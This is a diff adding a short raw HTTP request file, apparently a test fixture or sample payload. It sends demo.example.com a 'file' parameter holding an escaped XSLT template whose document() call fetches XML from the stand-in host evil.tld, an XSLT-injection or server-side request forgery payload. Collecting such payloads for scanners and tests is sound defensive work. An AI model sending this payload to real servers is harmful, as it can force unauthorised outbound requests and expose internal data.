@@ -1,0 +1,4 @@
+GET /a?file=\u003Cxsl:template%20match%3D\u0022/\u0022\u003E\u003Cxsl:copy-of%20select%3D\u0022document(\u0027http://evil.tld/x.xml\u0027)\u0022/\u003E\u003C/xsl:template\u003E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
